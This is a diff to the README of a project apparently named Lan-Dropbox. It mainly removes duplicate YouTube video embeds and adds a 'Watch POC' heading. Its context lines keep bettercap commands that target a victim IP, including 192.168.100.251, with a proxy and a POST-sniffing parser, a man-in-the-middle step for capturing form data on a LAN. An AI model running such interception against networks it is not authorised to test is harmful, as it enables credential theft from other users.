@@ -72,24 +72,15 @@ We should see all devices connected to our network, IP 192.168.100.251.
 bettercap -T [IP VÍCTIMA] --proxy -P POST
 ```
 
+
+
+Watch POC on Youtube:
+
 <div align="center">
   <a href="https://youtu.be/7wjA2p3Fxx0"><img src="https://github.com/pollonegro/Lan-Dropbox/blob/master/img/asas.png" alt="Youtube Video"></a>
 </div>
 
-[![Video mitmAp](https://youtu.be/7wjA2p3Fxx0/0.jpg)](https://youtu.be/7wjA2p3Fxx0)
 
-<a href="http://www.youtube.com/watch?feature=player_embedded&v=7wjA2p3Fxx0" target="_blank"><img src="http://img.youtube.com/vi/7wjA2p3Fxx0/0.jpg" 
-alt="Video mitmAp" width="240" height="180" border="10" /></a>
-
-[![Everything Is AWESOME](https://youtu.be/7wjA2p3Fxx0/0.jpg)](https://youtu.be/7wjA2p3Fxx0-Y "Everything Is AWESOME")
-
-<object width="425" height="350">
-  <param name="movie" value="https://youtu.be/7wjA2p3Fxx0" />
-  <param name="wmode" value="transparent" />
-  <embed src="https://youtu.be/7wjA2p3Fxx0"
-         type="application/x-shockwave-flash"
-         wmode="transparent" width="425" height="350" />
-</object>
 
 
 In my case it would be as follows: `bettercap -T 192.168.100.251 -proxy -P POST`
